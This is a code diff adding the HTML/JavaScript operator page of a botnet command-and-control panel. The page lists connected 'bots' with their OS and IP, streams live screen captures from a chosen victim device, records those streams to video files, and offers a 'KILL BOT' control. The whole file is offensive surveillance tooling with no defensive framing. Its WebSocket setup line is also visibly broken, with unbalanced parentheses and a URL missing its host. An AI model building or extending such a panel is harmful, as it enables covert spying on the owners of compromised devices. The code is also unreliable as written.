@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>C2 Control Panel</title>
+    <style>
+        body { background-color: #111; color: #0f0; font-family: monospace; margin: 0; display: flex; height: 100vh; }
+        #sidebar { width: 250px; background: #222; padding: 10px; overflow-y: auto; border-right: 1px solid #444; }
+        #main { flex: 1; display: flex; flex-direction: column; align-items: center; justify-content: center; position: relative; }
+        .device { padding: 10px; border: 1px solid #555; margin-bottom: 5px; cursor: pointer; }
+        .device:hover { background: #333; }
+        .device.active { background: #0f0; color: #000; }
+        #screen { max-width: 100%; max-height: 80vh; display: none; }
+        #controls { margin-top: 10px; display: none; }
+        button { background: #f00; color: #fff; border: none; padding: 10px; cursor: pointer; font-weight: bold; margin-right: 10px; }
+    </style>
+</head>
+<body>
+    <div id="sidebar">
+        <h3>Connected Bots</h3>
+        <div id="deviceList"></div>
+    </div>
+    <div id="main">
+        <h2 id="statusText">Select a device</h2>
+        <img id="screen" src="" />
+        <div id="controls">
+            <button id="btnRecord">RECORD</button>
+            <button id="btnKill" style="background:#800">KILL BOT</button>
+        </div>
+    </div>
+
+    <script>
+        let ws = new WebSocket((window.location.protocol === 'https:' ? 'wss://' : 'ws://' + window.location.host);
+        let activeDevice = null;
+        let devices = {};
+        let recorder, recordedChunks = [];
+        const img = document.getElementById('screen');
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+
+        ws.onmessage = (event) => {
+            const data = JSON.parse(event.data);
+            
+            if (data.type === 'new_device') {
+                devices[data.id] = data.info;
+                renderDevices();
+            } else if (data.type === 'device_offline') {
+                delete devices[data.id];
+                if (activeDevice === data.id) activeDevice = null;
+                renderDevices();
+                updateView();
+            } else if (data.type === 'frame' && data.id === activeDevice) {
+                img.src = 'data:image/jpeg;base64,' + data.payload;
+                img.style.display = 'block';
+                
+                if (recorder && recorder.state === 'recording') {
+                    img.onload = () => {
+                        if (canvas.width !== img.naturalWidth) {
+                            canvas.width = img.naturalWidth;
+                            canvas.height = img.naturalHeight;
+                        }
+                        ctx.drawImage(img, 0, 0);
+                    };
+                }
+            }
+        };
+
+        function renderDevices() {
+            const list = document.getElementById('deviceList');
+            list.innerHTML = '';
+            for (let id in devices) {
+                const div = document.createElement('div');
+                div.className = 'device' + (activeDevice === id ? ' active' : '');
+                div.innerHTML = `<b>${devices[id].device}</b><br>OS: ${devices[id].os}<br>IP: ${devices[id].ip}`;
+                div.onclick = () => { activeDevice = id; renderDevices(); updateView(); };
+                list.appendChild(div);
+            }
+        }
+
+        function updateView() {
+            const text = document.getElementById('statusText');
+            const controls = document.getElementById('controls');
+            if (activeDevice) {
+                text.innerText = 'Live View: ' + devices[activeDevice].device;
+                controls.style.display = 'block';
+            } else {
+                text.innerText = 'Select a device';
+                img.style.display = 'none';
+                controls.style.display = 'none';
+            }
+        }
+
+        document.getElementById('btnRecord').onclick = () => {
+            if (recorder && recorder.state === 'recording') {
+                recorder.stop();
+                document.getElementById('btnRecord').innerText = 'RECORD';
+            } else {
+                recordedChunks = [];
+                const stream = canvas.captureStream(10);
+                recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+                recorder.ondataavailable = (e) => { if (e.data.size > 0) recordedChunks.push(e.data); };
+                recorder.onstop = () => {
+                    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                    const url = URL.createObjectURL(blob);
+                    const a = document.createElement('a');
+                    a.href = url;
+                    a.download = 'Recording_' + Date.now() + '.webm';
+                    a.click();
+                };
+                recorder.start();
+                document.getElementById('btnRecord').innerText = 'STOP RECORD';
+            }
+        };
+
+        document.getElementById('btnKill').onclick = () => {
+            if (activeDevice) {
+                fetch('/kill/' + activeDevice, { method: 'POST' });
+                activeDevice = null;
+                updateView();
+            }
+        };
+    </script>
+</body>
+</html>
